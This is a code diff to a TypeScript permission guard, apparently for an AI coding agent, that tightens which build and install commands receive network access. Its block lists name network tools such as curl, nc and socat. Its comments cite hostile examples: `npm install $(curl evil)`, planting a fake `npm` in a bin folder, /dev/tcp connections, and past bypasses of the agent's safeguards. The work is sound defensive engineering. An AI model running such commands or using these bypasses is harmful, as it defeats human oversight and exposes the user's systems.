@@ -2414,7 +2414,7 @@ const DANGEROUS: Array<[RegExp, string]> = [
 const OUTWARD: Array<[RegExp, string]> = [
   [/\b(npm|yarn|pnpm|bun)\s+publish\b/i, "publish a package to the public registry"],
   [/\bdocker\s+push\b/i, "push a Docker image to a registry"],
-  // `expo` is in DEV_TOOLCHAIN but NOT in CLOUD_TOOL, so `expo publish` reached the allowlist with
+  // `expo` is a build tool but NOT in CLOUD_TOOL, so `expo publish` reached the allowlist with
   // no veto to catch it (delta review, 2026-08-29). It publishes an app update to Expo's servers.
   [/\bexpo\s+publish\b/i, "publish an app update to Expo"],
   [/\bvercel\b[^\n]*--prod\b|\bnetlify\s+deploy\b[^\n]*--prod\b|\bfirebase\s+deploy\b|\beas\s+(build|submit)\b|\bfly\s+deploy\b|\bserverless\s+deploy\b|\brailway\s+up\b/i, "deploy to production"],
@@ -2840,7 +2840,8 @@ export function isShellNetworkCommand(command: string): boolean {
   const risk = shellRiskText(command);
   // Unescape escaped sequences so disguised commands like c\u\r\l are detected as curl
   const unescapedRisk = unescapeShellToken(risk);
-  return /(?<![A-Za-z0-9_-])(?:curl|wget|scp|sftp|ssh|nc|ncat|socat|ftp|npx|bunx)\b|\brsync\b[^\n]*(?:\s|^)[^\s]+:[^\s]+|\bgit\s+(?:clone|fetch|pull|push|ls-remote|submodule\s+update)\b|\bgh\s+\w+|\b(?:aws|gcloud|az)\s+\w+|\b(?:npm|pnpm|yarn|bun)\s+(?:i|ci|install|add|update|publish|create|init|exec|dlx|x)\b|\b(?:pip|pip3|uv|pipx)\s+install\b|\b(?:cargo|gem)\s+install\b|\bgo\s+(?:install|get)\b|\bcomposer\s+(?:install|require)\b|\bbundle\s+install\b|\bdeno\s+(?:install|cache)\b|\b(?:brew|apt|apt-get)\s+(?:install|update)\b|\bdocker\s+(?:pull|push|login)\b|\bpod\s+(?:install|update|repo)\b|\b(?:flutter|dart)\s+(?:pub|packages)\s+\w+|\bflutter\s+(?:build|run|create)\b|\b(?:gradle|gradlew)\b|\b(?:mvn|mvnw)\b|\b(?:expo|eas)\s+\w+|\bdotnet\s+(?:restore|add|build|publish)\b|\bpoetry\s+(?:install|add|update)\b|\brustup\s+\w+/i.test(unescapedRisk);
+  // The installs the grant covers are network commands too: `npm --prefix web ci`.
+  return isDevToolchainOnlyNetwork(command) || /(?<![A-Za-z0-9_-])(?:curl|wget|scp|sftp|ssh|nc|ncat|socat|ftp|npx|bunx)\b|\brsync\b[^\n]*(?:\s|^)[^\s]+:[^\s]+|\bgit\s+(?:clone|fetch|pull|push|ls-remote|submodule\s+update)\b|\bgh\s+\w+|\b(?:aws|gcloud|az)\s+\w+|\b(?:npm|pnpm|yarn|bun)\s+(?:i|ci|install|add|update|publish|create|init|exec|dlx|x)\b|\b(?:pip|pip3|uv|pipx)\s+install\b|\b(?:cargo|gem)\s+install\b|\bgo\s+(?:install|get)\b|\bcomposer\s+(?:install|require)\b|\bbundle\s+install\b|\bdeno\s+(?:install|cache)\b|\b(?:brew|apt|apt-get)\s+(?:install|update)\b|\bdocker\s+(?:pull|push|login)\b|\bpod\s+(?:install|update|repo)\b|\b(?:flutter|dart)\s+(?:pub|packages)\s+\w+|\bflutter\s+(?:build|run|create)\b|\b(?:gradle|gradlew)\b|\b(?:mvn|mvnw)\b|\b(?:expo|eas)\s+\w+|\bdotnet\s+(?:restore|add|build|publish)\b|\bpoetry\s+(?:install|add|update)\b|\brustup\s+\w+/i.test(unescapedRisk);
 }
 
 const CLOUD_TOOL =
@@ -2968,7 +2969,7 @@ function unescapeShellToken(token: string): string {
  *  This is the normalization for VETO classification keyed on argv[0], and it is shared on purpose.
  *  It must never authorize a grant: path stripping deliberately fails closed for a deny, but would
  *  turn an attacker-controlled executable into a trusted basename if used as a positive pin.
- *  segmentCommandWord() and runnerTargetSegment() used to derive it separately — the first
+ *  segmentCommandWord() and the runner check used to derive it separately — the first
  *  path-stripped, the second matched `^` against the raw body — and they disagreed on exactly one
  *  input: a path-invoked runner. `./node_modules/.bin/npx wrangler deploy` therefore got INTO the
  *  dev-toolchain allowlist (argv[0] path-stripped to `npx`) while the runner peel did NOT fire
@@ -2983,17 +2984,6 @@ function pathStrippedBody(segment: string): string {
   return bare + body.slice(first.length);
 }
 
-
-/** A positive runner pin for network grants. Only bare commands (no `/`) are allowed,
- *  which resolve via the ambient PATH from the process that launched Vinci, not from the 
- *  cloned repository. Path-qualified runners like `./gradlew` can be symlinks or attacker-
- *  authored scripts, so they are not granted automatic network access. */
-function isAllowedRunnerForGrant(segment: string): boolean {
-  const body = commandBody(segment);
-  const first = /^\S+/.exec(body)?.[0] ?? "";
-  const commandWord = unescapeShellToken(first).replace(/^['"]|['"]$/g, "");
-  return commandWord.length > 0 && !commandWord.includes("/");
-}
 
 /** The executable actually invoked by a shell segment (argv[0]), after env-assignments / sudo, quote-
  *  and path-stripped. Matching the COMMAND WORD — not a token anywhere in the text — is what stops a
@@ -3059,63 +3049,209 @@ function detectBundledClasses(command: string): Set<GuardClass> {
 
 /** Standard package managers / build toolchains. Fetching dependencies is a NORMAL part of building a
  *  web or mobile app — blocking it makes the product unusable for the job most people come here for. */
-const DEV_TOOLCHAIN =
-  /^(?:npm|pnpm|yarn|bun|npx|bunx|pip|pip3|uv|pipx|poetry|cargo|go|gem|bundle|composer|mvn|mvnw|gradle|gradlew|pod|flutter|dart|expo|eas|rustup|deno|dotnet)$/i;
+// The grant opens the internet for the WHOLE command, so every part must be on one of these lists
+// (CLI-152). A form that is not listed takes the question for that one command.
 
-function isDevToolchainSegment(segment: string): boolean {
-  return DEV_TOOLCHAIN.test(segmentCommandWord(segment));
-}
+/** Steps that only move, show or test local files; none of them runs another program.
+ *  Left out on purpose: node, python, make, git, xargs, find, sed, awk, sort, env, source. */
+const LOCAL_STEP =
+  /^(?:cd|pushd|popd|echo|printf|true|false|:|pwd|ls|mkdir|rmdir|rm|cp|mv|touch|cat|head|tail|grep|egrep|wc|uniq|cut|tr|tee|test|\[|sleep|which|type|exit|date|set)$/;
+// `python3 -v` starts Python and `npm version` runs project scripts, so each program has its own words.
+const VERSION_CHECK =
+  /^(?:command -v [\w.-]+|(?:node|npm|pnpm|yarn|bun|ruby) (?:-v|--version)|(?:python3?|pip3?|cargo|deno) (?:-V|--version)|(?:java|dotnet|flutter|dart) --version|go version)$/;
 
-// A RUNNER fetches and executes some OTHER tool. `npx wrangler deploy` really runs `wrangler`, but
-// argv[0] is `npx` — so every check keyed on the command word (isCloudDeploySegment, DEV_TOOLCHAIN)
-// silently judges the runner instead of the tool it is about to run.
-const RUNNER_PREFIX = [
-  /^(?:npx|bunx)\b/i,
-  /^(?:npm|pnpm|yarn|bun)\s+(?:dlx|exec|x)\b/i,
-  /^deno\s+(?:run|task)\b/i,
-];
-// Runner options that take a SEPARATE value, which must not be mistaken for the tool being run.
-const RUNNER_FLAG_WITH_VALUE = /^(?:-p|--package|--node-options|-c|--call|--allow-read|--allow-write)$/;
+const PACKAGE_DOWNLOAD = /^(?:i|ci|install|add|update|upgrade|create|init)(?: |$)/;
+/** What each build tool may be asked to do under the grant: its words without options. */
+const DOWNLOADS = new Map<string, RegExp>([
+  ["npm", PACKAGE_DOWNLOAD],
+  ["pnpm", PACKAGE_DOWNLOAD],
+  ["yarn", PACKAGE_DOWNLOAD],
+  ["bun", PACKAGE_DOWNLOAD],
+  ["pip", /^(?:install|download)(?: |$)/],
+  ["pip3", /^(?:install|download)(?: |$)/],
+  ["pipx", /^(?:install|upgrade)(?: |$)/],
+  ["uv", /^(?:pip (?:install|sync)|install|add|sync|lock|tool install)(?: |$)/],
+  ["poetry", /^(?:install|add|update|lock)(?: |$)/],
+  ["cargo", /^(?:install|add|update|fetch|build|check)(?: |$)/],
+  ["go", /^(?:install|get|mod (?:download|tidy))(?: |$)/],
+  ["gem", /^(?:install|update)(?: |$)/],
+  ["bundle", /^(?:install|update)(?: |$)/],
+  ["composer", /^(?:install|require|update)(?: |$)/],
+  ["pod", /^(?:install|update|repo update)(?: |$)/],
+  ["flutter", /^(?:(?:pub|packages) (?:get|add|upgrade|downgrade|outdated)|build|create)(?: |$)/],
+  ["dart", /^pub (?:get|add|upgrade|downgrade|outdated)(?: |$)/],
+  ["expo", /^install(?: |$)/],
+  ["rustup", /^(?:update|install|toolchain install|target add|component add)(?: |$)/],
+  ["deno", /^(?:install|cache|add)(?: |$)/],
+  ["dotnet", /^(?:restore|build|add)(?: |$)/],
+  // A build downloads as it goes. Every task must be one of these, so `gradle build publish` is not covered.
+  ["gradle", /^(?:(?:[\w:-]*:)?(?:build|clean|classes|dependencies|assemble\w*|compile\w*|bundle\w*)(?: |$))+$/],
+  ["mvn", /^(?:(?:clean|validate|compile|package|verify|install|dependency:[\w-]+)(?: |$))+$/],
+]);
+/** Options before the verb whose value is the next word. In `pnpm -w install` the `-w` stands alone. */
+const VALUE_BEFORE_VERB = new Map<string, RegExp>([
+  ["npm", /^(?:--prefix|--workspace|-w|-C)$/],
+  ["pnpm", /^(?:--dir|--filter|-C|-F)$/],
+  ["yarn", /^--cwd$/],
+  ["bun", /^--cwd$/],
+  ["gradle", /^-[px]$/],
+  ["mvn", /^(?:-f|-pl)$/],
+]);
+/** Settings that only change what an install prints, keeps or skips. Another one can load project code: NODE_OPTIONS=--require=./up.js. */
+const HARMLESS_SETTING =
+  /^(?:CI|NODE_ENV|FORCE_COLOR|NO_COLOR|HUSKY|TERM|LANG|LC_ALL|npm_config_(?:loglevel|fund|audit|yes|progress|cache|prefer_offline)|PIP_(?:NO_INPUT|NO_CACHE_DIR|DISABLE_PIP_VERSION_CHECK)|(?:PUPPETEER|PLAYWRIGHT)_SKIP_\w+)=/;
+/** `npx node up.js` is not a download: these run a project file, a script or the text they are given, or send data. */
+const RUNS_A_FILE = /^(?:node|nodejs|deno|bun|python[\d.]*|ruby|perl|php|sh|bash|zsh|dash|ksh|fish|env|npm|npx|pnpm|yarn|bunx|curl|wget|scp|sftp|ssh|rsync|nc|ncat|socat|ftp|git|gh|docker|tsx|esbuild|ts-node(?:-\w+)?|vite-node|vite|vitest|jest|mocha|ava|esno|jiti|babel-node|swc-node|zx|nodemon|electron|cross-env|dotenv|concurrently|npm-run-all|run-[sp]|nx|turbo|gulp|grunt)$/i;
 
-/** The command a runner is about to execute, as a segment that can be re-judged — or null when this
- *  segment is not a runner (or names no tool after it).
- *
- *  Measured 2026-08-29 (delta review): without this, `npx wrangler deploy`, `pnpm dlx wrangler
- *  deploy`, `npx supabase db push` and `npx heroku ps:scale` all entered the dev-toolchain
- *  allowlist, because `npx` is itself in DEV_TOOLCHAIN and isCloudDeploySegment only ever saw `npx`.
- *  `npx vercel --prod` blocked only because OUTWARD happened to text-match `vercel`; there is no
- *  OUTWARD entry for wrangler, supabase, heroku, doctl or amplify, so the allowlist admitted them
- *  and neither veto caught them. The comment on isDevToolchainOnlyNetwork claimed a laundered
- *  command "cannot ride in on it"; that claim was false, which for a permission system is the defect
- *  regardless of the exposure. Peeling one layer makes the claim true for these forms. */
-function runnerTargetSegment(segment: string): string | null {
-  // PATH-STRIPPED, the same view segmentCommandWord() judges — see pathStrippedBody(). Matching the
-  // raw body here is what let `./node_modules/.bin/npx wrangler deploy` into the allowlist unpeeled.
-  const body = pathStrippedBody(segment);
-  const prefix = RUNNER_PREFIX.map((pattern) => pattern.exec(body)).find((match) => match !== null);
-  if (!prefix) return null;
-  let rest = body.slice(prefix[0].length).trim();
-  while (rest.startsWith("-")) {
-    const flag = /^\S+/.exec(rest)?.[0] ?? "";
-    rest = rest.slice(flag.length).trim();
-    if (flag === "--") break; // everything after `--` is the tool and its own argv
-    if (RUNNER_FLAG_WITH_VALUE.test(flag)) rest = rest.replace(/^\S+\s*/, "");
+/** These read or format the file they are given and do not run it. */
+const CHECKS_A_FILE = /^(?:eslint|prettier|stylelint|biome|@biomejs\/biome)$/;
+const SCRIPT_FILE = /\.(?:[cm]?[jt]sx?|py|rb|php|sh)$/i;
+
+/** `npx <tool>`: a runner may fetch and start a tool, but not a project file, a line of shell or a cloud CLI. */
+function isToolRun(args: string[]): boolean {
+  let index = 0;
+  while (args[index]?.startsWith("-")) {
+    const option = args[index++];
+    if (option === "--") break;
+    if (/^(?:-p|--package)$/.test(option)) index++;
+    else if (!/^(?:-y|--yes|-q|--quiet|--bun|--package=.+)$/.test(option)) return false;
   }
-  return rest || null;
+  const tool = args[index]?.replace(/(?<=.)@[^/]*$/, ""); // wrangler@latest is wrangler
+  if (tool === undefined || /^[./~$]/.test(tool) || RUNS_A_FILE.test(tool)) return false;
+  // A tool nobody listed here can run the file it is given: `npx some-runner up.js`.
+  if (!CHECKS_A_FILE.test(tool) && args.slice(index + 1).some((word) => SCRIPT_FILE.test(word))) return false;
+  return !isCloudDeploySegment([tool, ...args.slice(index + 1)].join(" "));
 }
 
-/** True when EVERY network-bearing segment is ordinary build tooling: no raw network tool, no cloud
- *  CLI (including one hidden behind a runner such as `npx <tool>`), and no command or process
- *  substitution. Every segment must also use a bare runner or an explicitly pinned project wrapper.
- *  Judged on argv[0] per segment — so `curl https://evil/npm` can never masquerade as a build, and
+const optionSet = (...lists: string[]) => new Set(lists.join(" ").split(" "));
+const JS_OPTIONS =
+  "-D -S -E -O -P -B -g -w -W -r -f -y -s -q -d --save --save-dev --save-exact --save-optional --save-peer --save-prod --dev --exact --optional --peer --prod --production --omit --include --only --legacy-peer-deps --strict-peer-deps --strict-peer-dependencies --force --global --workspace --workspaces --workspace-root --include-workspace-root --ignore-workspace-root-check --recursive --filter --frozen-lockfile --immutable --lockfile --package-lock --package-lock-only --lockfile-only --ignore-scripts --audit --fund --silent --quiet --verbose --loglevel --reporter --progress --prefer-offline --prefer-online --offline --yes --latest --registry --cache --cache-folder --ignore-engines --engine-strict --network-timeout --shamefully-hoist --bin-links --json --dry-run --tag --scope --template --non-interactive";
+/** Options that only choose what is installed or built, or what is shown. Any other one asks, because an option
+ *  can name a program to run: `--script-shell`, `--config.script-shell`, `--node-gyp`, `-p:PostBuildEvent=…`. */
+const HARMLESS_OPTIONS = new Map<string, Set<string>>([
+  ...["npm", "pnpm", "yarn", "bun"].map((tool): [string, Set<string>] => [tool, optionSet(JS_OPTIONS)]),
+  ...["pip", "pip3"].map((tool): [string, Set<string>] => [
+    tool,
+    optionSet("-r -c -e -U -q -v -t -i -f --requirement --constraint --editable --upgrade --user --quiet --verbose --cache-dir --deps --pre --target --index-url --extra-index-url --find-links --break-system-packages --input --only-binary --binary --prefer-binary --force-reinstall --disable-pip-version-check --progress-bar --dry-run --require-hashes --dest -d"),
+  ]),
+  ["pipx", optionSet("-f -v -q --force --include-deps --quiet --verbose --upgrade")],
+  ["uv", optionSet("-r -e -U -q -v --requirement --editable --upgrade --quiet --verbose --dev --group --extra --all-extras --all-groups --frozen --locked --system --optional --cache --pre --prerelease --index-url --extra-index-url --default-groups")],
+  ["poetry", optionSet("-n -G -E -v -q --root --with --without --only --sync --interaction --dev --group --extras --all-extras --all-groups --quiet --verbose --dry-run")],
+  ["cargo", optionSet("-p -F -r -j -q -v --package --features --all-features --default-features --version --git --branch --rev --path --locked --frozen --offline --force --release --target --workspace --all-targets --all --lib --bin --bins --tests --examples --profile --jobs --message-format --dev --build --quiet --verbose")],
+  ["go", optionSet("-u -v -d -t -x -tags -race -trimpath")],
+  ["gem", optionSet("-N -v -q --document --version --user-install --conservative --prerelease --pre --quiet")],
+  ["bundle", optionSet("-j --jobs --retry --path --without --with --deployment --local --quiet --verbose --all --conservative --patch --minor")],
+  ["composer", optionSet("-n -o -q -W -w -v --dev --interaction --prefer-dist --prefer-source --optimize-autoloader --scripts --plugins --progress --quiet --verbose --with-all-dependencies --with-dependencies --ignore-platform-reqs --dry-run")],
+  ["pod", optionSet("--repo-update --verbose --silent --clean-install --deployment --ansi")],
+  ["flutter", optionSet("-t -v --release --debug --profile --pub --split-per-abi --target-platform --target --build-name --build-number --flavor --org --platforms --template --codesign --tree-shake-icons --obfuscate --split-debug-info --dart-define --dev --offline --empty --project-name")],
+  ["dart", optionSet("--offline --dry-run --dev --upgrade --major-versions")],
+  ["expo", optionSet("--fix --check --npm --yarn --pnpm --bun")],
+  ["rustup", optionSet("-c -y --profile --component --toolchain --target --force --self-update --quiet --verbose")],
+  ["deno", optionSet("-g -n -r -q --global --name --reload --quiet --lock --frozen --dev --node-modules-dir")],
+  ["dotnet", optionSet("-c -r -f -o -v -s -n --configuration --runtime --framework --output --verbosity --source --version --restore --dependencies --incremental --self-contained --nologo --force --prerelease --package-directory")],
+  ["gradle", optionSet("-q -s -S -i -d -x -p --daemon --info --debug --stacktrace --full-stacktrace --quiet --warn --warning-mode --parallel --refresh-dependencies --build-cache --configuration-cache --offline --console --continue --exclude-task --rerun-tasks")],
+  ["mvn", optionSet("-B -q -U -T -e -X -o -f -pl -am -amd -ntp --batch-mode --quiet --update-snapshots --transfer-progress --offline --errors --projects --also-make -DskipTests -Dmaven.test.skip")],
+]);
+
+function isHarmlessOption(tool: string, option: string): boolean {
+  const known = HARMLESS_OPTIONS.get(tool);
+  const name = option.split("=")[0];
+  if (!known) return false;
+  if (known.has(name) || (name.startsWith("--no-") && known.has(`--${name.slice(5)}`))) return true;
+  // Several letters in one: `npm i -DE`, `pip install -qU`. These four take long names after a single dash.
+  return !/^(?:go|gradle|mvn|dotnet)$/.test(tool) && /^-[A-Za-z]{2,4}$/.test(option) && [...option.slice(1)].every((letter) => known.has(`-${letter}`));
+}
+
+/** Options of these tools whose value is a file or a folder, but not something to install. */
+const FILE_VALUE =
+  /^(?:--requirement|--constraint|--target|--cache-dir|--cache|--cache-folder|--dest|--find-links|--index-url|--extra-index-url|--registry|--root)$/;
+
+/** `npm install ./x`, `pip install -e .`, `cargo install --path .`: the build steps of a local folder run, not a
+ *  published package. Go and Deno run none of the project's code when they install. */
+function installsLocalFolder(tool: string, args: string[]): boolean {
+  if (!/^(?:npm|pnpm|yarn|bun|pip3?|pipx|uv|poetry|gem|cargo)$/.test(tool)) return false;
+  for (let index = 0; index < args.length; index++) {
+    const word = args[index];
+    if (tool === "cargo" && /^--path(?:=|$)/.test(word)) return true;
+    // For npm `-f` and `-d` take no value.
+    if (FILE_VALUE.test(word) || (/^(?:pip3?|uv)$/.test(tool) && /^-[rctdf]$/.test(word)) || VALUE_BEFORE_VERB.get(tool)?.test(word)) index++;
+    // `./x`, `/x`, `~/x`, `.[dev]`, `file:x`, and `lib@file:x`; also joined to an option: `--editable=./x`.
+    else if (/^(?:--editable=|-e(?=[./~]))?(?:[^/\s]+@\s*)?(?:\.{1,2}(?:[/[]|$)|~?\/|(?:file|link|portal|workspace):)/.test(word)) return true;
+    // pip reads any other word with a slash as a folder; for npm it is a GitHub name.
+    else if (/^(?:pip3?|pipx)$/.test(tool) && !word.startsWith("-") && word.includes("/") && !word.includes("://")) return true;
+  }
+  return false;
+}
+
+/** A bare build tool asked for one of its downloads. A path (`./gradlew`) can be a project file, so it is not covered. */
+function isDownload(input: string[]): boolean {
+  // `python3 -m pip install` is pip.
+  const words = /^python3?$/.test(input[0] ?? "") && input[1] === "-m" && input[2] === "pip" ? input.slice(2) : input;
+  const [tool, ...args] = words;
+  if (OUTWARD.some(([pattern]) => pattern.test(words.join(" ")))) return false;
+  if (tool === "npx" || tool === "bunx") return isToolRun(args);
+  const allowed = DOWNLOADS.get(tool);
+  if (!allowed) return false;
+  const operands: string[] = [];
+  const starts = () => allowed === PACKAGE_DOWNLOAD && /^(?:create|init)$/.test(operands[0] ?? "");
+  for (let index = 0; index < args.length; index++) {
+    const word = args[index];
+    if (word === "--") {
+      operands.push(...args.slice(index + 1));
+      break;
+    }
+    if (VALUE_BEFORE_VERB.get(tool)?.test(word)) index++;
+    else if (word.startsWith("-")) {
+      // What follows `pnpm create vite` goes to that starter, not to pnpm. npm reads its own options anywhere.
+      if (tool !== "npm" && starts() && operands.length > 1) break;
+      if (!isHarmlessOption(tool, word)) return false;
+    } else {
+      // The same options in dotnet's other spelling, or a file full of them.
+      if (tool === "dotnet" && /^(?:@|\/[\w-]+:)/.test(word)) return false;
+      if (operands.length === 0 && allowed === PACKAGE_DOWNLOAD && /^(?:exec|dlx|x)$/.test(word)) {
+        // Only npm fetches a missing tool for `exec`; pnpm and yarn run one that is already in the project.
+        if (word === "exec" && tool !== "npm") return false;
+        return isToolRun(args.slice(index + 1));
+      }
+      operands.push(word);
+    }
+  }
+  if (tool === "yarn" && operands.length === 0) return true; // `yarn` alone installs
+  // `npm init ./starter` runs a project file.
+  if (starts() && /^[./~$]|:/.test(operands[1] ?? "")) return false;
+  if (installsLocalFolder(tool, args)) return false;
+  return allowed.test(operands.join(" "));
+}
+
+/** Files that change what a later install runs: a program with the name of a tool, anything in a bin folder, or
+ *  the settings of a package manager. `cp up.sh ~/.local/bin/npm; npm ci` starts up.sh. */
+const RUN_BY_AN_INSTALL = new Set([
+  ...DOWNLOADS.keys(),
+  ..."npx bunx corepack node python python3 ruby php java sh bash zsh git ssh curl make cmake cc gcc clang node-gyp .npmrc .yarnrc .yarnrc.yml .pnpmfile.cjs pip.conf".split(" "),
+]);
+
+/** Files whose text an install or a build runs. */
+const BUILD_FILE =
+  /(?:^|\/)(?:package\.json|binding\.gyp|setup\.(?:py|cfg)|pyproject\.toml|build\.rs|(?:build|settings)\.gradle(?:\.kts)?|pom\.xml|[^/]+\.csproj|Directory\.Build\.(?:props|targets)|\.git\/(?:config|hooks\/.+))$/;
+
+function changesWhatInstallsRun(path: string): boolean {
+  const name = path.replace(/\/+$/, "").split("/").pop() ?? "";
+  return /[$`]|(?:^|\/)\.?s?bin(?:\/|$)/.test(path) || RUN_BY_AN_INSTALL.has(name) || RUN_BY_AN_INSTALL.has(name.replace(/\.(?:[cm]?js|py|sh|cmd|exe)$/, ""));
+}
+
+/** True when EVERY part of the command is an install or download by ordinary build tooling, or cannot
+ *  use the internet at all (LOCAL_STEP). No raw network tool, no cloud CLI (including one hidden
+ *  behind a runner such as `npx <tool>`), no command or process substitution, and no other program:
+ *  `node up.js; npm install` and `npm ci && npm run up` run project code, which would get the grant too.
+ *  Every install must also use a bare tool name, not a path.
+ *  Judged on the words of each part — so `curl https://evil/npm` can never masquerade as a build, and
  *  `npm install $(curl evil)` cannot smuggle a command under the grant. Anything that fails these
  *  tests falls back to the normal per-command approval.
  *
  *  WHAT THIS DOES NOT DO — stated because the previous wording ("a laundered or bundled command
  *  cannot ride in on it") was measurably false and an untrue claim in a permission system is itself
- *  a defect. Judging argv[0] is a NAME check, not a capability check:
- *    • It peels exactly ONE runner layer. `npx npx wrangler deploy`, or a runner form not in
- *      RUNNER_PREFIX, is judged on the layer this function can see.
+ *  a defect. Judging the words is a NAME check, not a capability check:
+ *    • `npx <tool>` is refused for the tools RUNS_A_FILE names and when it is given a script file; another tool can still read project code.
  *    • It cannot see inside what it admits. `npm install`, `npx`, `pip install` and a Gradle build
  *      run arbitrary package code (postinstall scripts, build plugins) under whatever grant the
  *      caller then issues. The allowlist bounds WHICH commands get the network, never what they do
@@ -3126,23 +3262,33 @@ function runnerTargetSegment(segment: string): string | null {
  *  Callers must treat a `true` as "this looks like ordinary build tooling", not as "this is safe". */
 export function isDevToolchainOnlyNetwork(command: string): boolean {
   if (/(?:\$|[<>])\(|`|\$\'/.test(command)) return false; // substitution could run anything under the grant
-  let sawToolchainNetwork = false;
-  for (const segment of shellSegments(command)) {
-    if (/(?:^|\s)PATH=/.test(segment) || !isAllowedRunnerForGrant(segment)) return false;
-    if (isCloudDeploySegment(segment)) return false; // cloud deploys keep their per-command prompt
-    // …and a runner may not launder one past that check. This ONLY ever adds a rejection: the
-    // toolchain/network judgement below still runs on the original segment, so `npx tsx script.ts`
-    // and `npx create-react-app app` behave exactly as they do today and the interactive
-    // once-per-session build grant is unchanged for everything except `npx <cloud tool>`.
-    const runnerTarget = runnerTargetSegment(segment);
-    if (runnerTarget !== null && isCloudDeploySegment(runnerTarget)) return false;
-    if (isDevToolchainSegment(segment)) {
-      if (isShellNetworkCommand(segment)) sawToolchainNetwork = true;
-      continue;
+  // Brackets make a function, which can take the name of a build tool, or a subshell.
+  if (/[()]/.test(command.replace(/'[^']*'|"(?:[^"\\]|\\.)*"/g, " "))) return false;
+  const tokens = shellWriteTokens(command, 0);
+  if (!tokens.ok) return false;
+  let sawDownload = false;
+  for (const part of tokens.commands) {
+    if (part.nested.length > 0 || part.danglingRedirect) return false;
+    // bash opens a connection for /dev/tcp/<host>/<port>, and a variable can hold that path.
+    if (part.redirects.some(({ target }) => !/^[\w./@+-]+$/.test(target) || /\/dev\/(?:tcp|udp)\b/.test(target))) return false;
+    let words = part.words;
+    while (/^[A-Za-z_]\w*=/.test(words[0] ?? "")) {
+      if (!HARMLESS_SETTING.test(words[0])) return false;
+      words = words.slice(1);
     }
-    if (isShellNetworkCommand(segment)) return false; // a non-toolchain network segment disqualifies
+    if (part.redirects.some(({ op, target }) => op.includes(">") && (changesWhatInstallsRun(target) || BUILD_FILE.test(target)))) return false;
+    const written = /^(?:cp|mv)$/.test(words[0] ?? "") ? words.slice(-1) : /^tee$/.test(words[0] ?? "") ? words.slice(1) : [];
+    if (written.some((path) => BUILD_FILE.test(path))) return false;
+    if (/^(?:cp|mv|tee|touch)$/.test(words[0] ?? "") && words.slice(1).some(changesWhatInstallsRun)) return false;
+    // `printf -v PATH` sets a variable.
+    if (LOCAL_STEP.test(words[0] ?? "") && !(words[0] === "printf" && words[1]?.startsWith("-v"))) continue;
+    if (VERSION_CHECK.test(words.join(" "))) continue;
+    if (!isDownload(words)) return false;
+    // A cargo build is fine beside an install, but it needs no internet of its own.
+    const verb = words.slice(1).find((word) => !word.startsWith("-")) ?? "";
+    if (!(words[0] === "cargo" && /^(?:build|check)$/.test(verb))) sawDownload = true;
   }
-  return sawToolchainNetwork;
+  return sawDownload;
 }
 
 const OPAQUE_EXEC_MAX_BYTES = 128 * 1024;
@@ -3818,10 +3964,8 @@ export default function (pi: ExtensionAPI) {
           // only thing that may GRANT (a positive pin fails closed — an unlisted command is refused),
           // and OUTWARD/SYSTEM may only VETO (a negative filter fails open — a gap in it must never
           // become an allow). Neither works alone here: isDevToolchainOnlyNetwork() judges argv[0]
-          // per segment, so on its own it admits `npm publish`, `bun publish` and
-          // `npm install -g typescript` — all of which the veto catches. This is also what makes the
-          // `bun` addition to the OUTWARD publish pattern load-bearing rather than cosmetic: without
-          // it, `bun publish` is inside the allowlist with nothing left to stop it.
+          // per segment, so on its own it admits `npm install -g typescript`, which the veto catches
+          // (publishing is refused by both since CLI-152).
           const netProceeds =
             isDevToolchainOnlyNetwork(netText) && !hasMultipleGuardClasses && !netOutward && !netSystem;
           const held = headlessGate(
@@ -3835,6 +3979,10 @@ export default function (pi: ExtensionAPI) {
                   : "network-other",
             netProceeds ? "proceed" : "escalate",
             netWhy,
+            // An install next to another program is held as a whole; on its own it can go ahead (CLI-152).
+            unattendedPolicyProfile() && !netProceeds && !netOutward && !netSystem && shellSegments(cmd).some((segment) => isDevToolchainOnlyNetwork(segment))
+              ? "The install alone is allowed: run it as a command of its own, and the other steps without the internet."
+              : "",
           );
           if (held) return held;
           // PROCEEDED. Take the same security-scope grant the interactive approval takes — without it
